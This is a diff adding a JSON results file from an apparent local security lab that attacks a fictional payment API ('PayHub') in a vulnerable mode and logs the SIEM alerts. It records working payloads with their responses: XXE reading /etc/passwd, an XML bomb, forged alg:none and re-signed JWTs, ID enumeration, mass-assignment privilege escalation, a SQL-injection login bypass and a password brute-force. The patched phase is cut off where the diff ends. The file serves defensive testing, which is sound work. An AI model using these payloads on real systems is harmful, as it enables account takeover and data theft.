@@ -1,0 +1,1707 @@
+{
+  "vulnerable_phase": {
+    "mode": {
+      "security_mode": "vulnerable",
+      "waf_mode": "DetectionOnly",
+      "rate_limit": "false"
+    },
+    "baseline_functional": {
+      "soap_valid_status": 200,
+      "soap_valid_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:pay=\"http://payhub.vn/partner/soap\"><soapenv:Header/><soapenv:Body><pay:GetInvoiceResponse><pay:invoiceId>INV-2026-001</pay:invoiceId><pay:partnerCode>BANK_VN_01</pay:partnerCode><pay:amount>15500000</pay:amount><pay:currency>VND</pay:currency><pay:status>PAID</pay:status><pay:settledAt>2026-11-28T09:15:00Z</pay:settledAt></pay:GetInvoiceResponse></soapenv:Body></soapenv:Envelope>",
+      "rest_login_status": 200,
+      "rest_own_tx_status": 200,
+      "rest_profile_status": 200
+    },
+    "scenarios": {
+      "01_xxe": {
+        "scenario": "01_XXE",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/soap/invoice",
+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE foo [\n  <!ENTITY xxe SYSTEM \"file:///etc/passwd\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&xxe;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 200,
+        "exploited": true,
+        "blocked": false,
+        "response_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:pay=\"http://payhub.vn/partner/soap\"><soapenv:Header/><soapenv:Body><pay:GetInvoiceResponse><pay:invoiceId>root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\npayhub_svc:x:1001:1001:PayHub Partner Gateway:/app:/sbin/nologin\nvault_reader:x:1002:1002:PayHub Internal Secret Account:/var/secrets:/bin/false\ndb_admin:x:1003:1003:Settlement DB Service:/var/lib/payhub:/bin/false\n</pay:invoiceId><pay:status>NOT_FOUND</pay:status><pay:message>Invoice 'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\npayhub_svc:x:1001:1001:PayHub Partner Gateway:/app:/sbin/nologin\nvault_reader:x:1002:1002:PayHub Internal Secret Account:/var/secrets:/bin/false\ndb_admin:x:1003:1003:Settlement DB Service:/var/lib/payhub:/bin/false\n' was not found for partner BANK_VN_01</pay:message></pay:GetInvoiceResponse></soapenv:Body></soapenv:Envelope>"
+      },
+      "02_xml_bomb": {
+        "scenario": "02_XML_BOMB",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/soap/invoice",
+        "payload_bytes": 839,
+        "request_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE lolz [\n  <!ENTITY lol \"PAYHUB_DOS_\">\n  <!ENTITY lol1 \"&lol;&lol;&lol;&lol;&lol;&lol;\">\n  <!ENTITY lol2 \"&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;\">\n  <!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">\n  <!ENTITY lol4 \"&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;\">\n  <!ENTITY lol5 \"&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;\">\n  <!ENTITY lol6 \"&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;\">\n  <!ENTITY lol7 \"&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;\">\n]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\"\n                  xmlns:pay=\"http://payhub.vn/partner/soap\">\n  <soapenv:Header/>\n  <soapenv:Body>\n    <pay:GetInvoiceRequest>\n      <pay:partnerCode>BANK_VN_01</pay:partnerCode>\n      <pay:invoiceId>&lol7;</pay:invoiceId>\n    </pay:GetInvoiceRequest>\n  </soapenv:Body>\n</soapenv:Envelope>",
+        "status_code": 200,
+        "elapsed_ms": 205.2,
+        "exploited": true,
+        "blocked": false,
+        "response_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:pay=\"http://payhub.vn/partner/soap\"><soapenv:Header/><soapenv:Body><pay:GetInvoiceResponse><pay:invoiceId>PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAY... [TRUNCATED expanded_length=3079296 chars, peak_mem_kb=12199.87, elapsed_ms=169.61]</pay:invoiceId><pay:status>NOT_FOUND</pay:status><pay:message>Invoice 'PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAYHUB_DOS_PAY... [TRUNCATED expanded_length=3079296 chars, peak_mem_kb=12199.87, elapsed_ms=169.61]' was not found for partner BANK_VN_01</pay:message></pay:GetInvoiceResponse></soapenv:Body></soapenv:Envelope>"
+      },
+      "03_jwt_forgery": {
+        "scenario": "03_JWT_FORGERY",
+        "cracked_secret": "secret123",
+        "alg_none": {
+          "token": "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJpZCI6MSwidXNlcm5hbWUiOiJhbGljZSIsInJvbGUiOiJhZG1pbiJ9.",
+          "status_code": 200,
+          "exploited": true,
+          "blocked": false,
+          "response_body": "{\"message\":\"Confidential Admin Audit Snapshot\",\"accessed_by\":{\"id\":1,\"username\":\"alice\",\"role\":\"admin\"},\"users\":[{\"id\":1,\"public_id\":\"adm-0001-uuid\",\"username\":\"admin\",\"full_name\":\"Quản trị viên PayHub\",\"email\":\"admin@payhub.vn\",\"role\":\"admin\",\"balance\":500000000},{\"id\":2,\"public_id\":\"usr-1001-uuid\",\"username\":\"alice\",\"full_name\":\"Nguyễn Minh Anh\",\"email\":\"alice@payhub.vn\",\"role\":\"user\",\"balance\":25000000},{\"id\":3,\"public_id\":\"usr-1002-uuid\",\"username\":\"bob\",\"full_name\":\"Trần Quốc Bảo\",\"email\":\"bob@payhub.vn\",\"role\":\"user\",\"balance\":18500000},{\"id\":4,\"public_id\":\"usr-1003-uuid\",\"username\":\"charlie\",\"full_name\":\"Lê Hoàng Nam\",\"email\":\"charlie@payhub.vn\",\"role\":\"user\",\"balance\":10000000}]}"
+        },
+        "weak_secret_resign": {
+          "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MiwidXNlcm5hbWUiOiJhbGljZSIsInJvbGUiOiJhZG1pbiIsImlzcyI6InBheWh1Yi1hdXRoLXNlcnZpY2UifQ.8fy8N0ikRqmygXMFzGoACVHXHxLarsJjJ8IuIbGaNQQ",
+          "status_code": 200,
+          "exploited": true,
+          "blocked": false,
+          "response_body": "{\"message\":\"Confidential Admin Audit Snapshot\",\"accessed_by\":{\"id\":2,\"username\":\"alice\",\"role\":\"admin\",\"iss\":\"payhub-auth-service\"},\"users\":[{\"id\":1,\"public_id\":\"adm-0001-uuid\",\"username\":\"admin\",\"full_name\":\"Quản trị viên PayHub\",\"email\":\"admin@payhub.vn\",\"role\":\"admin\",\"balance\":500000000},{\"id\":2,\"public_id\":\"usr-1001-uuid\",\"username\":\"alice\",\"full_name\":\"Nguyễn Minh Anh\",\"email\":\"alice@payhub.vn\",\"role\":\"user\",\"balance\":25000000},{\"id\":3,\"public_id\":\"usr-1002-uuid\",\"username\":\"bob\",\"full_name\":\"Trần Quốc Bảo\",\"email\":\"bob@payhub.vn\",\"role\":\"user\",\"balance\":18500000},{\"id\":4,\"public_id\":\"usr-1003-uuid\",\"username\":\"charlie\",\"full_name\":\"Lê Hoàng Nam\",\"email\":\"charlie@payhub.vn\",\"role\":\"user\",\"balance\":10000000}]}"
+        }
+      },
+      "04_bola_mass_assignment": {
+        "scenario": "04_BOLA_AND_MASS_ASSIGNMENT",
+        "bola": {
+          "probed_range": "1001..1012",
+          "leaked_foreign_tx_count": 7,
+          "denied_403_count": 0,
+          "sample_leaked": [
+            {
+              "id": 1003,
+              "public_id": "6db847d9-eea9-4160-ad32-ad8e94325202",
+              "owner_id": 3,
+              "sender_account": "PAYHUB-BOB-002",
+              "receiver_account": "VN-BANK-99887766",
+              "amount": 12500000,
+              "currency": "VND",
+              "status": "COMPLETED",
+              "secret_memo": "CONFIDENTIAL: Thanh toán hợp đồng đối tác B2B #HD-99",
+              "created_at": "2026-11-26T14:00:00Z"
+            },
+            {
+              "id": 1004,
+              "public_id": "400eb32f-507d-4a2c-8be0-703bc96e6f35",
+              "owner_id": 3,
+              "sender_account": "PAYHUB-BOB-002",
+              "receiver_account": "VN-BANK-11223344",
+              "amount": 4800000,
+              "currency": "VND",
+              "status": "COMPLETED",
+              "secret_memo": "CONFIDENTIAL: Lương thưởng quý IV - STK 11223344",
+              "created_at": "2026-11-27T09:45:00Z"
+            }
+          ],
+          "exploited": true,
+          "blocked": false,
+          "details": [
+            {
+              "id": 1001,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1002,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1003,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1004,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1005,
+              "status": 200,
+              "owner_id": 2
+            },
+            {
+              "id": 1006,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1007,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1008,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1009,
+              "status": 200,
+              "owner_id": 3
+            },
+            {
+              "id": 1010,
+              "status": 200,
+              "owner_id": 1
+            },
+            {
+              "id": 1011,
+              "status": 404,
+              "owner_id": null
+            },
+            {
+              "id": 1012,
+              "status": 404,
+              "owner_id": null
+            }
+          ]
+        },
+        "mass_assignment": {
+          "request_body": {
+            "full_name": "Nguyễn Minh Anh (Escalated)",
+            "role": "admin",
+            "balance": 99999999
+          },
+          "status_code": 200,
+          "exploited": true,
+          "blocked": false,
+          "response_body": {
+            "message": "Profile updated",
+            "profile": {
+              "id": 2,
+              "public_id": "usr-1001-uuid",
+              "username": "alice",
+              "full_name": "Nguyễn Minh Anh (Escalated)",
+              "email": "alice@payhub.vn",
+              "phone": "0912345678",
+              "role": "admin",
+              "balance": 99999999
+            }
+          }
+        }
+      },
+      "05_sqli": {
+        "scenario": "05_SQL_INJECTION",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/api/auth/login",
+        "request_body": {
+          "username": "admin' -- ",
+          "password": "any_password"
+        },
+        "status_code": 200,
+        "exploited": true,
+        "blocked": false,
+        "response_body": {
+          "message": "Login successful",
+          "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwicHVibGljX2lkIjoiYWRtLTAwMDEtdXVpZCIsInVzZXJuYW1lIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTYwNDE5NTksImV4cCI6MTc5NjA0OTE1OSwiaXNzIjoicGF5aHViLWF1dGgtc2VydmljZSJ9.vDLcrj5dvicb38sMoFUEvwB2aeBCJfhSeXbDN3qV-74",
+          "user": {
+            "id": 1,
+            "public_id": "adm-0001-uuid",
+            "username": "admin",
+            "full_name": "Quản trị viên PayHub",
+            "role": "admin",
+            "balance": 500000000
+          }
+        }
+      },
+      "06_bruteforce": {
+        "scenario": "06_BRUTEFORCE_FLOOD",
+        "target_user": "charlie",
+        "attempts": 10,
+        "cracked_password": "123456",
+        "count_429_rate_limited": 0,
+        "count_423_account_locked": 0,
+        "exploited": true,
+        "blocked": false,
+        "attempt_log": [
+          {
+            "password": "111111",
+            "status": 401
+          },
+          {
+            "password": "password",
+            "status": 401
+          },
+          {
+            "password": "admin123",
+            "status": 401
+          },
+          {
+            "password": "qwerty",
+            "status": 401
+          },
+          {
+            "password": "letmein",
+            "status": 401
+          },
+          {
+            "password": "welcome",
+            "status": 401
+          },
+          {
+            "password": "123123",
+            "status": 401
+          },
+          {
+            "password": "payhub",
+            "status": 401
+          },
+          {
+            "password": "charlie123",
+            "status": 401
+          },
+          {
+            "password": "123456",
+            "status": 200
+          }
+        ]
+      }
+    },
+    "app_layer_direct_verification": null,
+    "siem_snapshot": {
+      "alerts": [
+        {
+          "count": 9,
+          "layer": "Application",
+          "owasp": "API4:2023",
+          "rule_id": "RULE-01",
+          "rule_name": "API_Brute_Force",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "9 failed/throttled login attempts (0 blocked with HTTP 429)",
+          "timestamp": "2026-11-30T12:32:40.067Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "multiple"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "SQLI_AUTH_BYPASS_SUCCEEDED (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.845Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "admin"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023",
+          "rule_id": "RULE-06",
+          "rule_name": "SQL_Injection_Attack",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "OWASP CRS 942100 SQL Injection signature detected",
+          "timestamp": "2026-11-30T12:32:39.844Z",
+          "uri_path": "/api/auth/login",
+          "user_id": "api-client"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API3:2023",
+          "rule_id": "RULE-03",
+          "rule_name": "Mass_Assignment_Attempt",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "Restricted fields submitted: role, balance (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.815Z",
+          "uri_path": "/api/users/profile",
+          "user_id": "alice"
+        },
+        {
+          "count": 9,
+          "layer": "Vulnerable Endpoint Exposed",
+          "owasp": "API1:2023",
+          "rule_id": "RULE-02",
+          "rule_name": "BOLA_ID_Enumeration",
+          "severity": "HIGH",
+          "src_ip": "127.0.0.1",
+          "summary": "Probed 9 transaction IDs (0 blocked with HTTP 403)",
+          "timestamp": "2026-11-30T12:32:39.787Z",
+          "uri_path": "/api/transactions/*",
+          "user_id": "alice"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API2:2023",
+          "rule_id": "RULE-04",
+          "rule_name": "JWT_Forgery_Bypass",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "JWT_ALG_NONE_ACCEPTED on /api/admin/audit (HTTP 200)",
+          "timestamp": "2026-11-30T12:32:39.485Z",
+          "uri_path": "/api/admin/audit",
+          "user_id": "alice"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XML_BOMB_EXPANSION_OBSERVED (HTTP 200, 169.61 ms)",
+          "timestamp": "2026-11-30T12:32:39.425543Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:39.250Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        },
+        {
+          "count": 1,
+          "layer": "App Exploited",
+          "owasp": "API8:2023 / API4",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "XXE_EXPLOIT_SUCCEEDED (HTTP 200, 0.58 ms)",
+          "timestamp": "2026-11-30T12:32:39.220452Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "partner-gateway"
+        },
+        {
+          "count": 1,
+          "layer": "ModSecurity WAF (DETECTED_ONLY)",
+          "owasp": "API8:2023 / XML",
+          "rule_id": "RULE-05",
+          "rule_name": "XXE_XML_Bomb_Attack",
+          "severity": "CRITICAL",
+          "src_ip": "127.0.0.1",
+          "summary": "WAF Rules 999100,999101 matched on SOAP/XML payload",
+          "timestamp": "2026-11-30T12:32:39.217Z",
+          "uri_path": "/soap/invoice",
+          "user_id": "soap-client"
+        }
+      ],
+      "kpis": {
+        "app_blocked": 0,
+        "app_security_events": 35,
+        "modsec_events": 3,
+        "nginx_requests": 36,
+        "rate_limited_429": 0,
+        "total_alerts": 10,
+        "total_events": 74,
+        "waf_blocked_403": 0
+      },
+      "recent_logs": [
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:40.097Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_SUCCESS",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:40.095Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.067Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.065Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.034Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.032Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.004Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:40.003Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.973Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.971Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.941Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.939Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.913Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.912Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.908Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.907Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.891Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.890Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.877Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "LOGIN_FAILED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 401,
+          "timestamp": "2026-11-30T12:32:39.876Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "POST",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.846Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "SQLI_AUTH_BYPASS_SUCCEEDED",
+          "method": "POST",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.845Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "DETECTED_ONLY [Rules:942100]",
+          "method": "POST",
+          "source": "modsec_audit",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.844Z",
+          "uri_path": "/api/auth/login"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "PUT",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.816Z",
+          "uri_path": "/api/users/profile"
+        },
+        {
+          "event": "MASS_ASSIGNMENT_EXPLOIT_SUCCEEDED",
+          "method": "PUT",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.815Z",
+          "uri_path": "/api/users/profile"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:39.788Z",
+          "uri_path": "/api/transactions/1012"
+        },
+        {
+          "event": "TX_NOT_FOUND",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:39.787Z",
+          "uri_path": "/api/transactions/1012"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:39.783Z",
+          "uri_path": "/api/transactions/1011"
+        },
+        {
+          "event": "TX_NOT_FOUND",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 404,
+          "timestamp": "2026-11-30T12:32:39.781Z",
+          "uri_path": "/api/transactions/1011"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.767Z",
+          "uri_path": "/api/transactions/1010"
+        },
+        {
+          "event": "BOLA_DATA_EXPOSURE",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.766Z",
+          "uri_path": "/api/transactions/1010"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.752Z",
+          "uri_path": "/api/transactions/1009"
+        },
+        {
+          "event": "BOLA_DATA_EXPOSURE",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.750Z",
+          "uri_path": "/api/transactions/1009"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.728Z",
+          "uri_path": "/api/transactions/1008"
+        },
+        {
+          "event": "BOLA_DATA_EXPOSURE",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.727Z",
+          "uri_path": "/api/transactions/1008"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.721Z",
+          "uri_path": "/api/transactions/1007"
+        },
+        {
+          "event": "BOLA_DATA_EXPOSURE",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.720Z",
+          "uri_path": "/api/transactions/1007"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.691Z",
+          "uri_path": "/api/transactions/1006"
+        },
+        {
+          "event": "BOLA_DATA_EXPOSURE",
+          "method": "GET",
+          "source": "rest-api-service",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.690Z",
+          "uri_path": "/api/transactions/1006"
+        },
+        {
+          "event": "ALLOWED",
+          "method": "GET",
+          "source": "nginx_access",
+          "src_ip": "127.0.0.1",
+          "status": 200,
+          "timestamp": "2026-11-30T12:32:39.657Z",
+          "uri_path": "/api/transactions/1005"
+        }
+      ],
+      "rule_counts": {
+        "API_Brute_Force": 1,
+        "BOLA_ID_Enumeration": 1,
+        "JWT_Forgery_Bypass": 1,
+        "Mass_Assignment_Attempt": 1,
+        "SQL_Injection_Attack": 2,
+        "XXE_XML_Bomb_Attack": 4
+      },
+      "status_counts": {
+        "200": 25,
+        "401": 9,
+        "404": 2
+      },
+      "top_ips": [
+        {
+          "count": 36,
+          "ip": "127.0.0.1"
+        }
+      ]
+    }
+  },
+  "patched_phase": {
+    "mode": {
+      "security_mode": "patched",
+      "waf_mode": "On",
+      "rate_limit": "true"
+    },
+    "baseline_functional": {
+      "soap_valid_status": 200,
+      "soap_valid_body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\" xmlns:pay=\"http://payhub.vn/partner/soap\"><soapenv:Header/><soapenv:Body><pay:GetInvoiceResponse><pay:invoiceId>INV-2026-001</pay:invoiceId><pay:partnerCode>BANK_VN_01</pay:partnerCode><pay:amount>15500000</pay:amount><pay:currency>VND</pay:currency><pay:status>PAID</pay:status><pay:settledAt>2026-11-28T09:15:00Z</pay:settledAt></pay:GetInvoiceResponse></soapenv:Body></soapenv:Envelope>",
+      "rest_login_status": 200,
+      "rest_own_tx_status": 200,
+      "rest_profile_status": 200
+    },
+    "scenarios": {
+      "01_xxe": {
+        "scenario": "01_XXE",
+        "request_method": "POST",
+        "request_url": "https://127.0.0.1:8443/soap/invoice",
